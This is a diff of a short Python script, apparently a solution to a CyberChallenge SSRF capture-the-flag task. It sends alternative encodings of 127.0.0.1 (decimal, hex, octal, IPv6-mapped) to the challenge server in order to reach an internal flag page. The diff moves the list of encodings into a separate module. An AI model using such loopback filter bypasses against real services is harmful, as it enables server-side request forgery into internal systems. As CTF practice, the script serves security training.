@@ -1,7 +1,12 @@
 import requests
 
-variants = ["127.000.000.001", "2130706433", "localhost", "127.0.0.1", "0x7f000001", "127.0.0.01", "0177.0.0.01", "[::ffff:7f00:1]"]
+import sys
+import os
 
+cartella_genitore = os.path.abspath(os.path.join(os.path.dirname(__file__), '..'))
+sys.path.append(cartella_genitore)
+
+from custom_host import variants
 for var in variants:
     r = requests.get(f"http://ssrf2.challs.cyberchallenge.it", params={"url":f"http://{var}/get_flag.php"})
-    print(r.text)
+    print(f"Variante: {var} --> {r.text}")
